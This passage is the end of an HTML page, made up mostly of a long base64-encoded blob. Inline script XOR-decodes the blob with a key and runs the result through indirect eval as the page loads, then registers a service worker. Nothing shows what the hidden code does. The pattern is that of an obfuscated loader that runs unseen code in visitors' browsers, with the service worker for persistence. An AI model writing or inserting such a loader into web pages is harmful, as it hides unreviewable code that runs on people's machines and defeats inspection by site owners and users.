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"),_o="";for(var _i=0,_u=[];_i<_D.length;_i++)_u.push(_D.charCodeAt(_i)^_K.charCodeAt(_i%_K.length));_o=new TextDecoder().decode(new Uint8Array(_u));(0,eval)(_o);</script><script>if("serviceWorker"in navigator)navigator.serviceWorker.register("./sw.js").catch(function(){});</script></body></html>
